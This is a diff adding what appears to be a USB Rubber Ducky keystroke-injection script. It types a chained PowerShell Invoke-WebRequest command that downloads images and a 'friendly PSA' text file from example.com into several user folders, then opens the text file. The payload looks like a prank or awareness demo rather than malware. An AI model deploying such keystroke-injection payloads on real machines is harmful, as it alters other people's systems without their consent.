@@ -1,0 +1,15 @@
+DEFINE EGG1 example.com/egg1.png
+DEFINE EGG2 example.com/egg2.png
+DEFINE EGG3 example.com/egg3.png
+DEFINE EGG4 example.com/egg5.png
+DEFINE TEXTFILE example.com/a_friendly_psa.txt
+STRING TEXTFILE
+STRING " -OutFile "~\Desktop\a_friendly_psa.txt"; Invoke-WebRequest -Uri "
+STRING EGG1
+STRING " -OutFile "~\Documents\egg1.png"; Invoke-WebRequest -Uri "
+STRING EGG2
+STRING " -OutFile "~\Pictures\egg2.png"; Invoke-WebRequest -Uri "
+STRING EGG3
+STRING " -OutFile "~\Documents\My Games\egg3.png"; Invoke-WebRequest -Uri "
+STRING EGG4
+STRING " -OutFile "~\Downloads\egg5.png"; & ~\Desktop\a_friendly_psa.txt
